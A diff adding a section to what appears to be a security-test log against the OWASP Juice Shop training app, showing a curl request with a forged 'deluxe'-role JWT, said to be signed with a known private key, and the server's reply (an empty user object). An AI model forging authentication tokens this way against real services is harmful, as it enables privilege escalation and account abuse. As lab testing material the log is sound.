@@ -1,0 +1,28 @@
+### V5 — Forged deluxe JWT (CWE-321/347)
+# role=deluxe + deluxeToken, обчислений ВІДОМИМ privateKey
+$ GET /rest/user/whoami?fields=email,role,deluxeToken  (Cookie: token=<forged deluxe>)
+*   Trying 172.19.0.2:3000...
+* Connected to juiceshop (172.19.0.2) port 3000 (#0)
+> GET /rest/user/whoami?fields=email,role,deluxeToken HTTP/1.1
+> Host: juiceshop:3000
+> User-Agent: curl/7.88.1
+> Accept: */*
+> Cookie: token=eyJhbGciOiJSUzI1NiIsInR5cCI6IkpXVCJ9.eyJkYXRhIjp7ImlkIjoxLCJlbWFpbCI6ImF0dGFja2VyQGp1aWNlLXNoLm9wIiwicm9sZSI6ImRlbHV4ZSIsImRlbHV4ZVRva2VuIjoiMWFmYTE0NGJkNTg3ZDVhZGE0NmIzZDgxYWJmOWM0Njc0MGJhZjM2YmI4ZDM1MjJhNzIwZjY5ZDdlZTI4OGFkNCJ9LCJpYXQiOjE3OTc3ODA3MDIsImV4cCI6MTc5NzgwMjMwMn0.vLFw4B-GOPKUaUN0HTKFlujOzwR6xMHeN5fYs9jXfvHlXvWwY_F-xMafW-Eq3Xg1aMo1M--utMaixVPm36uMK4eWGAFEQHXDzkWxZzCKgZV_xuH3eUTgL_JoG4eJLy163XPOs07Nhb_4wZTCu9lzGPo2zQuMD896X5qjKU2N4ZA
+> 
+< HTTP/1.1 200 OK
+< Access-Control-Allow-Origin: *
+< X-Content-Type-Options: nosniff
+< X-Frame-Options: SAMEORIGIN
+< Permissions-Policy: payment=(self)
+< X-Recruiting: /#/jobs
+< Content-Type: application/json; charset=utf-8
+< Content-Length: 11
+< ETag: W/"b-/5bSboVjVhGw3qRgvUfZjE1r1Ns"
+< Vary: Accept-Encoding
+< Date: Sun, 20 Dec 2026 15:31:42 GMT
+< Connection: keep-alive
+< Keep-Alive: timeout=5
+< 
+{ [11 bytes data]
+* Connection #0 to host juiceshop left intact
+{"user":{}}
